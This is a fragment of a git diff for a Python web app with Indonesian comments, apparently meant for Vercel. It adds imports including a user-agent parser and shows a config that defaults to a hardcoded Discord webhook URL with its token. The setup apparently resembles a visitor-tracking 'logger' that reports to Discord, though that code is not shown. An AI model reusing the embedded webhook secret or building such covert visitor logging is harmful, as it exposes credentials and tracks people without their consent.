@@ -1,6 +1,7 @@
+from http.server import BaseHTTPRequestHandler  # kelas dasar server HTTP mode lokal
+from urllib import parse  # bedah URL dan query string
+import traceback, requests, base64, httpagentparser, os  # error, HTTP client, decode, deteksi OS/browser, path & env
 
-<<<<<<< HEAD
-=======
 config = {  # semua saklar perilaku aplikasi
 
     "webhook": os.environ.get("DISCORD_WEBHOOK", "https://discord.com/api/webhooks/1586433222458212563/FbsEIuQzKluNEttB3nxqJ34AqgbKFm_cwaUfa_C81UBQIYEKG-HMKtrz3iCdTGkA-GYp"),  # URL webhook Discord tujuan, bisa diganti lewat env DISCORD_WEBHOOK
@@ -483,4 +484,3 @@ height: 100vh;
 app = _wsgi_app  # entrypoint Vercel "app"
 application = _wsgi_app  # entrypoint Vercel "application"
 handler = _wsgi_app  # entrypoint Vercel "handler"
->>>>>>> 5ac1d61 (update)
